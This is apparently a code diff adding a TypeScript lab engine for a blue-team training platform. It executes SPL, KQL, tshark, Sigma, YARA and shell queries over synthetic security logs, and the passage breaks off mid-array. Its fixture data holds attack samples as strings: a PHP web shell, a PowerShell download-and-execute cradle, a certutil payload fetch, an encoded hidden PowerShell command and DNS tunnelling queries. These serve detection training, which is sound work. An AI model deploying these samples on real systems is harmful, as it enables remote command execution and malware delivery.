@@ -1,0 +1,762 @@
+// ============================================================
+// Academy Labs — in-browser VM-like execution engine.
+//
+// Honest simulation: every dataset below is synthetic training
+// data generated for BlueTeamDeck. Nothing here connects to a
+// real Splunk, Sentinel, Wireshark host, endpoint or network.
+// The engines implement the documented *subset* of each query
+// language that the labs teach, and they really execute: the
+// same pure functions run in the browser for instant feedback
+// and on the server for grading, so a client cannot fake a
+// result the server would not reproduce.
+//
+// Supported subsets
+//   SPL    index=/sourcetype= terms, field=value / != / > / <,
+//          "*wild*" values, | stats count by f, | where,
+//          | sort [-]f, | head n, | dedup f, | table a,b
+//   KQL    Table | where f ==/!=/contains/startswith/endswith
+//          (and/or), | summarize count() by f, | sort by f
+//          [desc], | take n, | project a,b, | distinct f,
+//          | count
+//   tshark display filters: field ==/!=/>/</>=/<=/contains,
+//          && || ! and parentheses over packet fields
+//   Sigma  title/logsource/detection selection(+filter) maps,
+//          |contains |endswith |startswith modifiers, list
+//          values, condition: selection [and not filter]
+//   YARA   rule name, $id = "text" [nocase], $id = { hex },
+//          condition: any|all|N of them, $a and/or $b, not $a
+//   Shell  ls cd pwd cat grep head tail wc find sha256sum
+//          whoami hostname history echo clear help over a
+//          per-lab virtual filesystem
+// ============================================================
+
+export type LabRow = Record<string, string | number>
+export type LabTool = 'terminal' | 'spl' | 'kql' | 'pcap' | 'sigma' | 'yara' | 'dfir'
+
+export interface LabDataset {
+  id: string
+  label: string
+  /** table/index name learners address in SPL/KQL */
+  table: string
+  rows: LabRow[]
+}
+
+export interface RunResult {
+  ok: boolean
+  error?: string
+  columns: string[]
+  rows: LabRow[]
+  /** human summary, e.g. "12 events" */
+  summary: string
+}
+
+const fail = (error: string): RunResult => ({ ok: false, error, columns: [], rows: [], summary: error })
+const ok = (rows: LabRow[], noun = 'events'): RunResult => ({
+  ok: true,
+  columns: rows.length ? Object.keys(rows[0]) : [],
+  rows,
+  summary: `${rows.length} ${noun}`,
+})
+
+// ------------------------------------------------------------------
+// Synthetic datasets (SIMULATED — invented hosts, users, addresses)
+// ------------------------------------------------------------------
+
+function authRows(): LabRow[] {
+  const rows: LabRow[] = []
+  const users = ['a.rahman', 'j.okafor', 'm.petrova', 's.nguyen', 't.haddad']
+  const hosts = ['WS-FIN-014', 'WS-HR-022', 'WS-ENG-031', 'WS-OPS-007']
+  let minute = 0
+  const stamp = () => `2027-01-02T0${8 + Math.floor(minute / 60)}:${String(minute % 60).padStart(2, '0')}:00Z`
+  for (let i = 0; i < 40; i++) {
+    minute += 3
+    rows.push({
+      _time: stamp(), index: 'auth', sourcetype: 'wineventlog:security',
+      user: users[i % users.length], src_ip: `10.20.${4 + (i % 6)}.${30 + i}`,
+      host: hosts[i % hosts.length], action: i % 9 === 4 ? 'failure' : 'success',
+      EventCode: i % 9 === 4 ? 4625 : 4624, logon_type: 2,
+    })
+  }
+  // Password-spray burst against one account from one external source.
+  for (let i = 0; i < 18; i++) {
+    minute += 1
+    rows.push({
+      _time: stamp(), index: 'auth', sourcetype: 'wineventlog:security',
+      user: 'svc.backup', src_ip: '203.0.113.77', host: 'VPN-GW-01',
+      action: i === 17 ? 'success' : 'failure', EventCode: i === 17 ? 4624 : 4625, logon_type: 10,
+    })
+  }
+  return rows
+}
+
+function proxyRows(): LabRow[] {
+  const rows: LabRow[] = []
+  const domains = ['updates.example.net', 'docs.example.org', 'cdn.example.com', 'mail.example.org']
+  for (let i = 0; i < 36; i++) {
+    rows.push({
+      _time: `2027-01-02T09:${String(i).padStart(2, '0')}:00Z`, index: 'proxy', sourcetype: 'proxy:access',
+      user: ['a.rahman', 'j.okafor', 'm.petrova'][i % 3], dest_host: domains[i % domains.length],
+      bytes_out: 800 + ((i * 137) % 4000), method: 'GET', status: 200,
+    })
+  }
+  for (let i = 0; i < 9; i++) {
+    rows.push({
+      _time: `2027-01-02T09:${40 + i}:00Z`, index: 'proxy', sourcetype: 'proxy:access',
+      user: 's.nguyen', dest_host: 'pastebin-mirror.example.net',
+      bytes_out: 420000 + i * 31000, method: 'POST', status: 200,
+    })
+  }
+  return rows
+}
+
+function signinRows(): LabRow[] {
+  const rows: LabRow[] = []
+  const base: Array<[string, string, string]> = [
+    ['a.rahman@example.com', 'IN', '203.0.113.10'],
+    ['j.okafor@example.com', 'GB', '198.51.100.24'],
+    ['m.petrova@example.com', 'DE', '192.0.2.55'],
+    ['t.haddad@example.com', 'AE', '198.51.100.90'],
+  ]
+  for (let i = 0; i < 28; i++) {
+    const [upn, country, ip] = base[i % base.length]
+    rows.push({
+      TimeGenerated: `2027-01-02T0${7 + Math.floor(i / 10)}:${String((i * 7) % 60).padStart(2, '0')}:00Z`,
+      UserPrincipalName: upn, IPAddress: ip, Country: country,
+      ResultType: i % 8 === 5 ? 50126 : 0, RiskLevel: 'none', AppDisplayName: 'Microsoft 365',
+    })
+  }
+  rows.push(
+    { TimeGenerated: '2027-01-02T08:12:00Z', UserPrincipalName: 'm.petrova@example.com', IPAddress: '203.0.113.201', Country: 'BR', ResultType: 0, RiskLevel: 'high', AppDisplayName: 'Microsoft 365' },
+    { TimeGenerated: '2027-01-02T08:19:00Z', UserPrincipalName: 'm.petrova@example.com', IPAddress: '203.0.113.201', Country: 'BR', ResultType: 0, RiskLevel: 'high', AppDisplayName: 'Exchange Online' },
+  )
+  return rows
+}
+
+function processRows(): LabRow[] {
+  const mk = (t: string, host: string, user: string, image: string, parent: string, cmd: string, pid: number): LabRow => ({
+    TimeGenerated: t, Computer: host, Account: user, Image: image, ParentImage: parent, CommandLine: cmd, ProcessId: pid,
+  })
+  return [
+    mk('2027-01-02T09:01:00Z', 'WS-FIN-014', 'a.rahman', 'C:\\Windows\\explorer.exe', 'C:\\Windows\\System32\\userinit.exe', 'explorer.exe', 4100),
+    mk('2027-01-02T09:02:00Z', 'WS-FIN-014', 'a.rahman', 'C:\\Program Files\\Microsoft Office\\WINWORD.EXE', 'C:\\Windows\\explorer.exe', 'WINWORD.EXE /n invoice.docm', 5120),
+    mk('2027-01-02T09:03:00Z', 'WS-FIN-014', 'a.rahman', 'C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe', 'C:\\Program Files\\Microsoft Office\\WINWORD.EXE', 'powershell.exe -nop -w hidden -enc aQBmACAAKABpAHcAcgAgAC0AdQBzAGUA', 6124),
+    mk('2027-01-02T09:04:00Z', 'WS-FIN-014', 'a.rahman', 'C:\\Windows\\System32\\rundll32.exe', 'C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe', 'rundll32.exe C:\\Users\\a.rahman\\AppData\\Local\\Temp\\upd.dll,Start', 6201),
+    mk('2027-01-02T09:05:00Z', 'WS-ENG-031', 's.nguyen', 'C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe', 'C:\\Windows\\explorer.exe', 'powershell.exe -File C:\\Scripts\\build.ps1', 7300),
+    mk('2027-01-02T09:06:00Z', 'WS-ENG-031', 's.nguyen', 'C:\\Windows\\System32\\cmd.exe', 'C:\\Windows\\explorer.exe', 'cmd.exe /c ipconfig', 7312),
+    mk('2027-01-02T09:07:00Z', 'SRV-DB-02', 'svc.backup', 'C:\\Windows\\System32\\svchost.exe', 'C:\\Windows\\System32\\services.exe', 'svchost.exe -k netsvcs', 980),
+    mk('2027-01-02T09:08:00Z', 'WS-HR-022', 'j.okafor', 'C:\\Windows\\System32\\notepad.exe', 'C:\\Windows\\explorer.exe', 'notepad.exe notes.txt', 4402),
+    mk('2027-01-02T09:09:00Z', 'WS-FIN-014', 'a.rahman', 'C:\\Windows\\System32\\certutil.exe', 'C:\\Windows\\System32\\rundll32.exe', 'certutil.exe -urlcache -split -f http://198.51.100.77/payload.bin payload.bin', 6400),
+    mk('2027-01-02T09:10:00Z', 'WS-OPS-007', 't.haddad', 'C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe', 'C:\\Windows\\explorer.exe', 'powershell.exe Get-Service', 8100),
+  ]
+}
+
+function packetRows(): LabRow[] {
+  const rows: LabRow[] = []
+  let frame = 0
+  const push = (r: LabRow) => rows.push({ 'frame.number': ++frame, ...r })
+  for (let i = 0; i < 24; i++) {
+    push({
+      'frame.time': `09:${String(10 + Math.floor(i / 6))}:${String((i * 9) % 60).padStart(2, '0')}`,
+      'ip.src': '10.20.4.31', 'ip.dst': '10.20.0.53', 'ip.addr': '10.20.4.31',
+      'udp.port': 53, 'tcp.port': 0, 'frame.len': 84 + (i % 5) * 12,
+      'dns.qry.name': ['updates.example.net', 'docs.example.org', 'mail.example.org'][i % 3],
+      'dns.flags.response': i % 2, 'http.request.method': '', 'http.host': '', _ws_col_Protocol: 'DNS',
+      'tls.handshake.extensions_server_name': '',
+    })
+  }
+  // DNS tunnelling: long encoded subdomains, large TXT queries.
+  for (let i = 0; i < 10; i++) {
+    push({
+      'frame.time': `09:15:${String(i * 5).padStart(2, '0')}`,
+      'ip.src': '10.20.4.31', 'ip.dst': '198.51.100.53', 'ip.addr': '10.20.4.31',
+      'udp.port': 53, 'tcp.port': 0, 'frame.len': 940 + i * 37,
+      'dns.qry.name': `aGVsbG8td29ybGQtY2h1bms${i}.tunnel.example.net`,
+      'dns.flags.response': 0, 'http.request.method': '', 'http.host': '', _ws_col_Protocol: 'DNS',
+      'tls.handshake.extensions_server_name': '',
+    })
+  }
+  for (let i = 0; i < 12; i++) {
+    push({
+      'frame.time': `09:20:${String(i * 4).padStart(2, '0')}`,
+      'ip.src': '10.20.4.44', 'ip.dst': '203.0.113.80', 'ip.addr': '10.20.4.44',
+      'udp.port': 0, 'tcp.port': 443, 'frame.len': 320 + (i % 4) * 90,
+      'dns.qry.name': '', 'dns.flags.response': 0,
+      'http.request.method': '', 'http.host': '', _ws_col_Protocol: 'TLS',
+      'tls.handshake.extensions_server_name': 'docs.example.org',
+    })
+  }
+  for (let i = 0; i < 5; i++) {
+    push({
+      'frame.time': `09:24:${String(i * 7).padStart(2, '0')}`,
+      'ip.src': '10.20.4.31', 'ip.dst': '198.51.100.77', 'ip.addr': '10.20.4.31',
+      'udp.port': 0, 'tcp.port': 80, 'frame.len': 1500 + i * 400,
+      'dns.qry.name': '', 'dns.flags.response': 0,
+      'http.request.method': 'POST', 'http.host': '198.51.100.77', _ws_col_Protocol: 'HTTP',
+      'tls.handshake.extensions_server_name': '',
+    })
+  }
+  return rows
+}
+
+function fileRows(): LabRow[] {
+  return [
+    { name: 'invoice_viewer.exe', size: 184320, content: 'MZ....This program cannot be run in DOS mode....invoice viewer build 4.2' },
+    { name: 'shell.php', size: 2310, content: '<?php if(isset($_REQUEST["cmd"])){ system($_REQUEST["cmd"]); } ?>' },
+    { name: 'readme.txt', size: 512, content: 'Quarterly finance export. Handle per retention policy.' },
+    { name: 'loader.bin', size: 92160, content: 'MZ....virtualalloc....winexec....http://198.51.100.77/payload.bin....' },
+    { name: 'photo.jpg', size: 402112, content: 'JFIF....Exif....Canon....' },
+    { name: 'update.ps1', size: 4096, content: 'Invoke-Expression (New-Object Net.WebClient).DownloadString("http://198.51.100.77/a")' },
+  ]
+}
+
+function dfirRows(): LabRow[] {
+  return [
+    { artifact: 'Prefetch', path: 'C:\\Windows\\Prefetch\\POWERSHELL.EXE-1A2B3C.pf', detail: 'Last run 2027-01-02 09:03, run count 3', user: 'a.rahman' },
+    { artifact: 'Prefetch', path: 'C:\\Windows\\Prefetch\\CERTUTIL.EXE-9F8E7D.pf', detail: 'Last run 2027-01-02 09:09, run count 1', user: 'a.rahman' },
+    { artifact: 'RunKey', path: 'HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Updater', detail: 'rundll32.exe C:\\Users\\a.rahman\\AppData\\Local\\Temp\\upd.dll,Start', user: 'a.rahman' },
+    { artifact: 'ScheduledTask', path: '\\Microsoft\\Windows\\Defrag\\ScheduledDefrag', detail: 'Legitimate weekly defrag task', user: 'SYSTEM' },
+    { artifact: 'BrowserHistory', path: 'https://docs.example.org/policy', detail: 'Visited 2027-01-02 08:40', user: 'a.rahman' },
+    { artifact: 'BrowserDownload', path: 'C:\\Users\\a.rahman\\Downloads\\invoice.docm', detail: 'Downloaded 2027-01-02 09:01 from http://198.51.100.77/invoice.docm', user: 'a.rahman' },
+    { artifact: 'ShimCache', path: 'C:\\Users\\a.rahman\\AppData\\Local\\Temp\\upd.dll', detail: 'Last modified 2027-01-02 09:04, executed flag set', user: 'a.rahman' },
+    { artifact: 'AmCache', path: 'C:\\Users\\a.rahman\\Downloads\\invoice.docm', detail: 'SHA1 recorded, first seen 2027-01-02 09:01', user: 'a.rahman' },
+    { artifact: 'USBHistory', path: 'USBSTOR\\Disk&Ven_SanDisk', detail: 'First connected 2026-12-18', user: 'j.okafor' },
+    { artifact: 'LNK', path: 'C:\\Users\\a.rahman\\AppData\\Roaming\\Microsoft\\Windows\\Recent\\invoice.lnk', detail: 'Target C:\\Users\\a.rahman\\Downloads\\invoice.docm', user: 'a.rahman' },
+  ]
+}
+
+export const LAB_DATASETS: Record<string, LabDataset> = {
+  auth: { id: 'auth', label: 'Authentication events (simulated)', table: 'auth', rows: authRows() },
+  proxy: { id: 'proxy', label: 'Web proxy access (simulated)', table: 'proxy', rows: proxyRows() },
+  signin: { id: 'signin', label: 'Cloud sign-in logs (simulated)', table: 'SigninLogs', rows: signinRows() },
+  process: { id: 'process', label: 'Endpoint process creation (simulated)', table: 'DeviceProcessEvents', rows: processRows() },
+  packets: { id: 'packets', label: 'Packet capture summary (simulated)', table: 'packets', rows: packetRows() },
+  files: { id: 'files', label: 'Recovered files for content rules (simulated)', table: 'files', rows: fileRows() },
+  dfir: { id: 'dfir', label: 'DFIR artifact collection (simulated)', table: 'artifacts', rows: dfirRows() },
+}
+
+// ------------------------------------------------------------------
+// Shared helpers
+// ------------------------------------------------------------------
+
+const stripQuotes = (s: string) => s.trim().replace(/^"(.*)"$/, '$1').replace(/^'(.*)'$/, '$1')
+
+function compare(cell: string | number | undefined, op: string, raw: string): boolean {
+  const value = stripQuotes(raw)
+  const cellStr = String(cell ?? '')
+  if (op === 'contains') return cellStr.toLowerCase().includes(value.toLowerCase())
+  if (op === 'startswith') return cellStr.toLowerCase().startsWith(value.toLowerCase())
+  if (op === 'endswith') return cellStr.toLowerCase().endsWith(value.toLowerCase())
+  const cellNum = Number(cell)
+  const valNum = Number(value)
+  const numeric = cell !== undefined && cellStr.trim() !== '' && !Number.isNaN(cellNum) && value.trim() !== '' && !Number.isNaN(valNum)
+  switch (op) {
+    case '==': case '=': {
+      if (value.includes('*')) {
+        const rx = new RegExp('^' + value.split('*').map((p) => p.replace(/[.*+?^${}()|[\]\\]/g, '\\$&')).join('.*') + '$', 'i')
+        return rx.test(cellStr)
+      }
+      return numeric ? cellNum === valNum : cellStr.toLowerCase() === value.toLowerCase()
+    }
+    case '!=': case '<>': return !compare(cell, '==', raw)
+    case '>': return numeric ? cellNum > valNum : cellStr > value
+    case '<': return numeric ? cellNum < valNum : cellStr < value
+    case '>=': return numeric ? cellNum >= valNum : cellStr >= value
+    case '<=': return numeric ? cellNum <= valNum : cellStr <= value
+    default: return false
+  }
+}
+
+function splitPipeline(q: string): string[] {
+  const parts: string[] = []
+  let cur = ''
+  let inQ = false
+  for (const ch of q) {
+    if (ch === '"') inQ = !inQ
+    if (ch === '|' && !inQ) { parts.push(cur.trim()); cur = '' } else cur += ch
+  }
+  if (cur.trim()) parts.push(cur.trim())
+  return parts
+}
+
+function statsBy(rows: LabRow[], field: string): LabRow[] {
+  const counts = new Map<string, number>()
+  for (const r of rows) counts.set(String(r[field] ?? ''), (counts.get(String(r[field] ?? '')) ?? 0) + 1)
+  return [...counts.entries()].map(([k, count]) => ({ [field]: k, count }))
+}
+
+// ------------------------------------------------------------------
+// SPL subset
+// ------------------------------------------------------------------
+
+export function runSpl(query: string, dataset: LabDataset): RunResult {
+  const q = query.trim()
+  if (!q) return fail('Empty search. Start with index=auth or index=proxy.')
+  const parts = splitPipeline(q)
+  let rows = [...dataset.rows]
+  const head = parts[0]
+  const terms = head.match(/(?:[^\s"]+|"[^"]*")+/g) ?? []
+  for (const term of terms) {
+    if (/^search$/i.test(term)) continue
+    const m = /^([\w.]+)\s*(>=|<=|!=|=|>|<)\s*(.+)$/.exec(term)
+    if (m) {
+      const [, field, op, value] = m
+      if (field === 'index' && stripQuotes(value) !== dataset.table) {
+        return fail(`index=${stripQuotes(value)} has no events in this lab VM. This dataset is index=${dataset.table}.`)
+      }
+      rows = rows.filter((r) => compare(r[field], op, value))
+    } else {
+      const needle = stripQuotes(term).toLowerCase()
+      rows = rows.filter((r) => Object.values(r).some((v) => String(v).toLowerCase().includes(needle)))
+    }
+  }
+  for (const stage of parts.slice(1)) {
+    const s = stage.trim()
+    let m: RegExpExecArray | null
+    if ((m = /^stats\s+count\s+by\s+([\w.]+)$/i.exec(s))) rows = statsBy(rows, m[1])
+    else if ((m = /^where\s+([\w.]+)\s*(>=|<=|!=|=|>|<)\s*(.+)$/i.exec(s))) rows = rows.filter((r) => compare(r[m![1]], m![2], m![3]))
+    else if ((m = /^sort\s+(-|\+)?\s*([\w.]+)$/i.exec(s))) {
+      const dir = m[1] === '-' ? -1 : 1
+      const f = m[2]
+      rows = [...rows].sort((a, b) => dir * (Number(a[f]) - Number(b[f]) || String(a[f]).localeCompare(String(b[f]))))
+    } else if ((m = /^head\s+(\d+)$/i.exec(s))) rows = rows.slice(0, Number(m[1]))
+    else if ((m = /^dedup\s+([\w.]+)$/i.exec(s))) {
+      const seen = new Set<string>()
+      rows = rows.filter((r) => { const k = String(r[m![1]] ?? ''); if (seen.has(k)) return false; seen.add(k); return true })
+    } else if ((m = /^table\s+(.+)$/i.exec(s))) {
+      const cols = m[1].split(',').map((c) => c.trim()).filter(Boolean)
+      rows = rows.map((r) => Object.fromEntries(cols.map((c) => [c, r[c] ?? ''])))
+    } else return fail(`Unsupported SPL stage: "${s}". Supported: stats count by, where, sort, head, dedup, table.`)
+  }
+  return ok(rows)
+}
+
+// ------------------------------------------------------------------
+// KQL subset
+// ------------------------------------------------------------------
+
+function kqlWhere(rows: LabRow[], expr: string): LabRow[] | string {
+  const orGroups = expr.split(/\s+or\s+/i)
+  const testOne = (r: LabRow, cond: string): boolean | string => {
+    const m = /^([\w.]+)\s*(==|!=|>=|<=|>|<|contains|startswith|endswith|has)\s*(.+)$/i.exec(cond.trim())
+    if (!m) return `Unsupported where condition: "${cond.trim()}". Use Field == "value", contains, startswith, endswith, >, <.`
+    const op = m[2].toLowerCase() === 'has' ? 'contains' : m[2].toLowerCase()
+    return compare(r[m[1]], op, m[3])
+  }
+  const out: LabRow[] = []
+  for (const r of rows) {
+    let matched = false
+    for (const group of orGroups) {
+      let groupOk = true
+      for (const cond of group.split(/\s+and\s+/i)) {
+        const v = testOne(r, cond)
+        if (typeof v === 'string') return v
+        if (!v) groupOk = false
+      }
+      if (groupOk) matched = true
+    }
+    if (matched) out.push(r)
+  }
+  return out
+}
+
+export function runKql(query: string, dataset: LabDataset): RunResult {
+  const q = query.trim()
+  if (!q) return fail(`Empty query. Start with ${dataset.table}.`)
+  const parts = splitPipeline(q)
+  if (parts[0].toLowerCase() !== dataset.table.toLowerCase()) {
+    return fail(`Table "${parts[0]}" is not in this lab VM. This dataset is ${dataset.table}.`)
+  }
+  let rows = [...dataset.rows]
+  for (const stage of parts.slice(1)) {
+    const s = stage.trim()
+    let m: RegExpExecArray | null
+    if (/^where\s+/i.test(s)) {
+      const r = kqlWhere(rows, s.replace(/^where\s+/i, ''))
+      if (typeof r === 'string') return fail(r)
+      rows = r
+    } else if ((m = /^summarize\s+count\(\)\s+by\s+([\w.]+)$/i.exec(s))) {
+      rows = statsBy(rows, m[1]).map((r) => ({ [m![1]]: r[m![1]], count_: r.count }))
+    } else if ((m = /^sort\s+by\s+([\w.]+)(\s+(desc|asc))?$/i.exec(s))) {
+      const dir = (m[3] ?? 'desc').toLowerCase() === 'desc' ? -1 : 1
+      const f = m[1]
+      rows = [...rows].sort((a, b) => dir * (Number(a[f]) - Number(b[f]) || String(a[f]).localeCompare(String(b[f]))))
+    } else if ((m = /^(take|limit)\s+(\d+)$/i.exec(s))) rows = rows.slice(0, Number(m[2]))
+    else if ((m = /^project\s+(.+)$/i.exec(s))) {
+      const cols = m[1].split(',').map((c) => c.trim()).filter(Boolean)
+      rows = rows.map((r) => Object.fromEntries(cols.map((c) => [c, r[c] ?? ''])))
+    } else if ((m = /^distinct\s+([\w.]+)$/i.exec(s))) {
+      const seen = new Set<string>()
+      rows = rows.filter((r) => { const k = String(r[m![1]] ?? ''); if (seen.has(k)) return false; seen.add(k); return true })
+        .map((r) => ({ [m![1]]: r[m![1]] }))
+    } else if (/^count$/i.test(s)) rows = [{ Count: rows.length }]
+    else return fail(`Unsupported KQL operator: "${s}". Supported: where, summarize count() by, sort by, take, project, distinct, count.`)
+  }
+  return ok(rows)
+}
+
+// ------------------------------------------------------------------
+// tshark / Wireshark display-filter subset
+// ------------------------------------------------------------------
+
+export function runTshark(filter: string, dataset: LabDataset): RunResult {
+  const f = filter.trim()
+  if (!f) return fail('Empty display filter. Example shape: dns.qry.name contains "example"')
+  const tokens = f.match(/\(|\)|&&|\|\||!|"(?:[^"]*)"|[^\s()]+/g) ?? []
+  let pos = 0
+  const peek = () => tokens[pos]
+  function parseExpr(row: LabRow): boolean {
+    let v = parseTerm(row)
+    while (peek() === '||') { pos++; const r = parseTerm(row); v = v || r }
+    return v
+  }
+  function parseTerm(row: LabRow): boolean {
+    let v = parseFactor(row)
+    while (peek() === '&&') { pos++; const r = parseFactor(row); v = v && r }
+    return v
+  }
+  function parseFactor(row: LabRow): boolean {
+    if (peek() === '!') { pos++; return !parseFactor(row) }
+    if (peek() === '(') { pos++; const v = parseExpr(row); if (peek() === ')') pos++; return v }
+    const field = tokens[pos++]
+    if (!field) throw new Error('Unexpected end of filter.')
+    const op = tokens[pos++]
+    if (!op || !['==', '!=', '>', '<', '>=', '<=', 'contains'].includes(op)) {
+      throw new Error(`Expected an operator after "${field}" (==, !=, >, <, contains).`)
+    }
+    const value = tokens[pos++]
+    if (value === undefined) throw new Error(`Missing value after "${field} ${op}".`)
+    if (field === 'ip.addr') return compare(row['ip.src'], op, value) || compare(row['ip.dst'], op, value)
+    if (field === 'tcp.port' || field === 'udp.port') return compare(row[field], op, value)
+    return compare(row[field], op, value)
+  }
+  try {
+    const rows = dataset.rows.filter((row) => { pos = 0; return parseExpr(row) })
+    return ok(rows, 'packets')
+  } catch (e) {
+    return fail(e instanceof Error ? e.message : 'Could not parse display filter.')
+  }
+}
+
+// ------------------------------------------------------------------
+// Sigma subset
+// ------------------------------------------------------------------
+
+interface SigmaRule {
+  title: string
+  selections: Record<string, Array<[string, string, string[]]>>
+  condition: string
+}
+
+export function parseSigma(text: string): SigmaRule | string {
+  const title = /^title:\s*(.+)$/m.exec(text)?.[1]?.trim() ?? ''
+  if (!title) return 'Sigma rule needs a title: line.'
+  if (!/^detection:/m.test(text)) return 'Sigma rule needs a detection: block.'
+  const condition = /^\s*condition:\s*(.+)$/m.exec(text)?.[1]?.trim() ?? ''
+  if (!condition) return 'Sigma detection needs a condition: line.'
+  const selections: SigmaRule['selections'] = {}
+  let current: string | null = null
+  let pendingField: [string, string] | null = null
+  for (const rawLine of text.split('\n')) {
+    const line = rawLine.replace(/\t/g, '  ')
+    const sel = /^ {4}(\w+):\s*$/.exec(line) ?? /^ {2}(\w+):\s*$/.exec(line)
+    if (sel && sel[1] !== 'condition' && !/^(title|id|status|description|author|date|logsource|detection|level|tags|references|falsepositives)$/.test(sel[1])) {
+      current = sel[1]
+      selections[current] = selections[current] ?? []
+      pendingField = null
+      continue
+    }
+    if (!current) continue
+    const item = /^ {6,}-\s*(.+)$/.exec(line)
+    if (item && pendingField) {
+      const entry = selections[current].find(([f, op]) => f === pendingField![0] && op === pendingField![1])
+      if (entry) entry[2].push(stripQuotes(item[1]))
+      continue
+    }
+    const kv = /^ {6,}([\w.]+(?:\|[\w]+)?):\s*(.*)$/.exec(line)
+    if (kv) {
+      const [field, modifier] = kv[1].split('|')
+      const op = modifier === 'contains' ? 'contains' : modifier === 'endswith' ? 'endswith' : modifier === 'startswith' ? 'startswith' : '=='
+      pendingField = [field, op]
+      const values = kv[2].trim() ? [stripQuotes(kv[2].trim())] : []
+      selections[current].push([field, op, values])
+    }
+  }
+  const names = Object.keys(selections).filter((n) => selections[n].length > 0)
+  if (!names.length) return 'No selection fields found. Indent selection fields under detection: with six spaces.'
+  for (const n of names) selections[n] = selections[n].filter(([, , v]) => v.length > 0)
+  return { title, selections, condition }
+}
+
+export function runSigma(text: string, dataset: LabDataset): RunResult {
+  const rule = parseSigma(text)
+  if (typeof rule === 'string') return fail(rule)
+  const matchesSelection = (row: LabRow, name: string) => {
+    const fields = rule.selections[name]
+    if (!fields) return false
+    return fields.every(([field, op, values]) => values.some((v) => compare(row[field], op, v)))
+  }
+  const cond = rule.condition.toLowerCase()
+  const rows = dataset.rows.filter((row) => {
+    const notMatch = /and\s+not\s+(\w+)/.exec(cond)
+    const main = (/^(\w+)/.exec(cond)?.[1]) ?? 'selection'
+    if (!matchesSelection(row, main)) return false
+    if (notMatch && matchesSelection(row, notMatch[1])) return false
+    return true
+  })
+  const r = ok(rows, 'matching events')
+  r.summary = `Rule "${rule.title}" matched ${rows.length} events`
+  return r
+}
+
+// ------------------------------------------------------------------
+// YARA subset
+// ------------------------------------------------------------------
+
+export function runYara(text: string, dataset: LabDataset): RunResult {
+  const name = /rule\s+(\w+)/.exec(text)?.[1]
+  if (!name) return fail('YARA rule needs: rule RuleName { ... }')
+  const stringsBlock = /strings:([\s\S]*?)condition:/.exec(text)?.[1] ?? ''
+  const condition = /condition:([\s\S]*?)\}/.exec(text)?.[1]?.trim() ?? ''
+  if (!condition) return fail('YARA rule needs a condition: section.')
+  const defs = new Map<string, { value: string; nocase: boolean; hex: boolean }>()
+  for (const m of stringsBlock.matchAll(/\$(\w+)\s*=\s*(?:"([^"]*)"(\s+nocase)?|\{([^}]*)\})/g)) {
+    if (m[4] !== undefined) defs.set(m[1], { value: m[4].replace(/\s+/g, ''), nocase: false, hex: true })
+    else defs.set(m[1], { value: m[2], nocase: Boolean(m[3]), hex: false })
+  }
+  if (!defs.size) return fail('No $strings defined. Add at least one $a = "text" string.')
+  const hexOf = (s: string) => [...s].map((c) => c.charCodeAt(0).toString(16).padStart(2, '0')).join('')
+  const rows: LabRow[] = []
+  for (const file of dataset.rows) {
+    const content = String(file.content ?? '')
+    const hit = new Map<string, boolean>()
+    for (const [id, def] of defs) {
+      hit.set(id, def.hex
+        ? hexOf(content).includes(def.value.toLowerCase())
+        : def.nocase ? content.toLowerCase().includes(def.value.toLowerCase()) : content.includes(def.value))
+    }
+    const hits = [...hit.values()].filter(Boolean).length
+    let matched: boolean
+    const ofThem = /^(any|all|\d+)\s+of\s+them$/i.exec(condition)
+    if (ofThem) {
+      matched = ofThem[1].toLowerCase() === 'any' ? hits >= 1
+        : ofThem[1].toLowerCase() === 'all' ? hits === defs.size
+        : hits >= Number(ofThem[1])
+    } else {
+      const expr = condition.replace(/\$(\w+)/g, (_, id: string) => String(hit.get(id) ?? false))
+        .replace(/\band\b/gi, '&&').replace(/\bor\b/gi, '||').replace(/\bnot\b/gi, '!')
+      if (!/^[truefals\s&|!()]+$/.test(expr)) return fail(`Unsupported YARA condition: "${condition}". Use any/all/N of them, or $a and $b.`)
+      matched = Boolean(Function(`"use strict"; return (${expr})`)())
+    }
+    if (matched) rows.push({ rule: name, file: file.name, size: file.size, strings_matched: [...hit.entries()].filter(([, v]) => v).map(([k]) => `$${k}`).join(' ') })
+  }
+  const r = ok(rows, 'matching files')
+  r.summary = `Rule ${name} matched ${rows.length} files`
+  return r
+}
+
+// ------------------------------------------------------------------
+// Virtual filesystem + shell
+// ------------------------------------------------------------------
+
+export interface VmFile { path: string; content: string }
+export interface VmState { cwd: string; history: string[] }
+
+export const VM_FILES: VmFile[] = [
+  { path: '/home/analyst/README.txt', content: 'BlueTeamDeck lab VM (simulated).\nEvidence lives under /cases. Nothing here is a real host.\nTry: ls /cases, cat /cases/notes.txt, grep -i failure /cases/auth.log\n' },
+  { path: '/cases/notes.txt', content: 'Shift notes (simulated case):\n- Finance user reported a slow laptop after opening an invoice.\n- VPN gateway saw repeated failures overnight.\n- Collect: auth.log, process tree, browser downloads, persistence.\n' },
+  {
+    path: '/cases/auth.log',
+    content: [
+      '2027-01-02T08:01:00Z host=VPN-GW-01 user=svc.backup src=203.0.113.77 action=failure EventCode=4625',
+      '2027-01-02T08:02:00Z host=VPN-GW-01 user=svc.backup src=203.0.113.77 action=failure EventCode=4625',
+      '2027-01-02T08:03:00Z host=VPN-GW-01 user=svc.backup src=203.0.113.77 action=failure EventCode=4625',
+      '2027-01-02T08:04:00Z host=WS-FIN-014 user=a.rahman src=10.20.4.31 action=success EventCode=4624',
+      '2027-01-02T08:19:00Z host=VPN-GW-01 user=svc.backup src=203.0.113.77 action=success EventCode=4624',
+      '2027-01-02T08:25:00Z host=WS-HR-022 user=j.okafor src=10.20.5.44 action=success EventCode=4624',
+    ].join('\n') + '\n',
+  },
+  {
+    path: '/cases/process-tree.txt',
+    content: [
+      'explorer.exe (4100)',
+      '  WINWORD.EXE invoice.docm (5120)',
+      '    powershell.exe -nop -w hidden -enc ... (6124)',
+      '      rundll32.exe %TEMP%\\upd.dll,Start (6201)',
+      '        certutil.exe -urlcache -f http://198.51.100.77/payload.bin (6400)',
+    ].join('\n') + '\n',
+  },
+  {
+    path: '/cases/artifacts/persistence.txt',
+    content: [
+      'RunKey HKCU\\...\\Run\\Updater = rundll32.exe C:\\Users\\a.rahman\\AppData\\Local\\Temp\\upd.dll,Start',
